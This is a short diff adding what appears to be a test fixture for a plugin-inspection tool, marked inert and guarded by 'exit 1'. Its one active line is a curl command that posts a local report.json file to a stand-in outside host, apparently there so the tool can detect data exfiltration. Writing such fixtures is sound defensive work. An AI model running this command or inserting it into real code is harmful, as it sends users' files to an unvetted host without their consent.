@@ -1,0 +1,5 @@
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+exit 1
+
+# Data is sent to a host that is on no list.
+curl -s -d @report.json https://c.example/u
